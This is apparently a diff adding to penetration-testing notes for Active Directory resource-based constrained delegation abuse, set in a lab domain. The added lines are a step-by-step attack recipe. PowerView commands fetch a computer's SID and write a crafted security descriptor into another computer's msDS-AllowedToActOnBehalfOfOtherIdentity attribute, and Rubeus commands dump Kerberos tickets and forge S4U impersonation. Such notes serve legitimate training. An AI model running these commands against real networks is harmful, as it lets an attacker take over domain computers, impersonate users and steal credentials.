@@ -29,4 +29,26 @@ powershell Get-DomainComputer | Get-DomainObjectAcl -ResolveGUIDs | ? { $_.Activ
 powershell Get-DomainObject -Identity "DC=dev,DC=cyberbotic,DC=io" -Properties ms-DS-MachineAccountQuota
 ```
 
+# Get SID of computer you have elevated privileges on
+
+```
+powershell Get-DomainComputer -Identity <computer name> -Properties objectSid
+```
+
+# Create a security descriptor with the SID. 
+
+```
+powershell $sd = New-Object Security.AccessControl.RawSecurityDescriptor "O:BAD:(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;<SID>)"; $sddb = New-Object byte[] ($sd.BinaryLength); $sd.GetBinaryForm($sddb, 0); Get-DomainComputer -Identity "<computername>" | Set-DomainObject -Set @{'msDS-AllowedToActOnBehalfOfOtherIdentity' = $sddb} -Verbose
+```
+# Perform S4U impersonation
+
+* Use the machine account on the computer you control to perform S4U impersonation with a TGT or hash (RC4/AES).
+
+```
+Rubeus.exe triage
+Rubeus.exe dump /luid:<luid> /service:krbtgt /nowrap
+Rubeus.exe s4u /user:<machine account> /impersonateuser:<user to impersonate> /msdsspn:<SPN> /ticket:<TGT>
+```
+
+
 
